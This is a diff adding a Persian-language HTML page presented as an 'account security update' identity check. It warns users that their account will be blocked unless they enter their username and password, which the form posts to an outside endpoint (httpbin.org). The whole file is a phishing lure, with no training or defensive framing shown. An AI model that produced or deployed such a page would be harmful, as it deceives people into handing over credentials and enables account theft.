@@ -1,0 +1,23 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>بروزرسانی امنیتی حساب</title>
+    <style>
+        body { font-family: Arial, sans-serif; background-color: #f4f4f4; display: flex; justify-content: center; align-items: center; height: 100vh; }
+        .container { background: white; padding: 20px; border-radius: 5px; box-shadow: 0 0 10px rgba(0,0,0,0.1); width: 300px; text-align: center; }
+        input { width: 90%; padding: 10px; margin: 10px 0; border: 1px solid #ccc; border-radius: 3px; }
+        button { background-color: #007bff; color: white; padding: 10px 20px; border: none; border-radius: 3px; cursor: pointer; width: 100%; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h2>تایید هویت</h2>
+        <p>لطفاً برای جلوگیری از مسدودی حساب، اطلاعات زیر را وارد کنید:</p>
+        <form action="https://httpbin.org/post" method="POST">
+            <input type="text" name="username" placeholder="نام کاربری" required>
+            <input type="password" name="password" placeholder="رمز عبور" required>
+            <button type="submit">تایید</button>
+        </form>
+    </div>
+</body>
+</html>
